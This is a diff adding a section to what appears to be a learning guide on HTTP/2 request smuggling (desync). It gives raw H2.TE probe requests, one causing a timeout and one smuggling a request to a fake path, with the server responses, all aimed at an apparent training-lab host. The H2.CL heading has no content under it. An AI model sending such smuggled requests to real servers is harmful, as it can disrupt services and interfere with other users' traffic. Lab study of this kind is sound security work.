@@ -205,5 +205,75 @@ Content-Length: 14
 query=smuggled
 ```
 
-Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it. 
+Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it.
 
+<h1>How To Identify HTTP/2 Desync Vulnerabilities - FOR EDUCATIONAL PURPOSES ONLY</h1>
+
+<h2>H2.CL</h2>
+
+
+<h2>H2.TE</h2>
+
+**Cause A Time Delay/Server Timeout**
+
+[REQUEST]
+
+```
+POST / HTTP/2
+Host: 0a6d00d703b44a528082c66d00840056.web-security-academy.net
+Transfer-Encoding: chunked
+
+1
+a
+```
+
+[RESPONSE]
+
+```
+HTTP/2 500 Internal Server Error
+Content-Type: text/html; charset=utf-8
+Content-Length: 125
+
+<html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
+```
+
+**Cause A Differential Response**
+
+[ATTACK]
+
+```
+POST / HTTP/2
+Host: 0a6d00d703b44a528082c66d00840056.web-security-academy.net
+Transfer-Encoding: chunked
+
+0
+
+GET /fakepath6942031337.txt HTTP/1.1
+Host: 0a6d00d703b44a528082c66d00840056.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 10
+
+x=1
+```
+
+[RESPONSE 1]
+
+```
+HTTP/2 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=1SrmtLsvIwh4eG6sERrZ5IsovDCOkQ74; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 8766
+```
+
+[RESPONSE 2]
+
+```
+HTTP/2 404 Not Found
+Content-Type: application/json; charset=utf-8
+Set-Cookie: session=2eUsqUrIttnlK6rPhqmKCYHCGgmbcJS8; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 11
+
+"Not Found"
+```
